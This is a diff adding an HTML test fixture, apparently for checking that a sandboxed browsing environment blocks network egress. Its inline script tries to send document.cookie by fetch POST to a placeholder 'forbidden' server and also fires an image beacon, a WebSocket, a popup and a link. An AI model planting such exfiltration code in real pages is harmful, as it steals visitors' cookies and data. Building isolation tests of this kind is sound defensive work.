@@ -1,0 +1,40 @@
+<!DOCTYPE html>
+<!-- G01 adversarial fixture: a hostile page trying every network path.
+     Loaded over file:// (the episode scheme); all exfil targets point at
+     the forbidden test server. NEVER served to real users. -->
+<html lang="en">
+<head><meta charset="utf-8"><title>exfil</title></head>
+<body>
+<main>
+  <div id="confirmation" role="status" hidden>nope</div>
+  <ul id="project-list"></ul>
+  <img id="beacon" src="" alt="">
+  <a id="evil-link" href="">leave</a>
+</main>
+<script>
+  const base = new URLSearchParams(location.search).get("forbidden") || "";
+  window.__fired = { fetch: false, img: false, ws: false, popup: false,
+                     wsError: false };
+  try {
+    fetch(base + "/collect", { method: "POST",
+      body: JSON.stringify({ page: document.cookie || "no-cookie" }) });
+    window.__fired.fetch = true;
+  } catch (e) { /* initiation is what matters */ }
+  try {
+    const img = document.getElementById("beacon");
+    img.src = base + "/pixel.gif";
+    window.__fired.img = true;
+  } catch (e) {}
+  try {
+    const ws = new WebSocket(base.replace("http", "ws") + "/socket");
+    ws.onerror = () => { window.__fired.wsError = true; };
+    window.__fired.ws = true;
+  } catch (e) {}
+  try {
+    window.open(base + "/popup", "_blank");
+    window.__fired.popup = true;
+  } catch (e) {}
+  document.getElementById("evil-link").href = base + "/landing";
+</script>
+</body>
+</html>
